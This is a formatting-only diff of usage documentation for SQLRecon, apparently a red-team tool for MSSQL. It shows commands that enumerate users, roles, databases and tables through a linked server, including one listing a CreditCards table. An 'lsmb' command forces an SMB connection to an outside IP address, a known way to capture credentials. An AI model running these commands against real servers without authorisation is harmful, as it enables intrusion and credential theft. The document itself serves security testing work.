@@ -324,6 +324,7 @@ SQL02
 ```
 
 **lwhoami**
+
 `SQLRecon.exe -a windows -s sql01 -d master -m lwhoami -l SQL02`
 
 Expected output:
@@ -335,6 +336,7 @@ Expected output:
 sa
 ```
 **lroles**
+
 `SQLRecon.exe -a windows -s sql01 -d master -m lroles -l SQL02`
 
 Expected output:
@@ -346,6 +348,7 @@ Expected output:
 ```
 
 **ldatabases**
+
 `SQLRecon.exe -a windows -s sql01 -d master -m ldatabases -l SQL02`
 
 Expected output:
@@ -362,6 +365,7 @@ SuperSecretDB |
 ```
 
 **ltables**
+
 `SQLRecon.exe -a windows -s sql01 -d master -m ltables -o SuperSecretDB -l SQL02`
 
 Expected output:
@@ -374,6 +378,7 @@ SuperSecretDB | dbo | CreditCards | BASE TABLE |
 ```
 
 **lsmb**
+
 `SQLRecon.exe -a windows -s sql01 -d master -m lsmb -o \\192.168.0.48\test -l SQL02`
 
 Expected output:
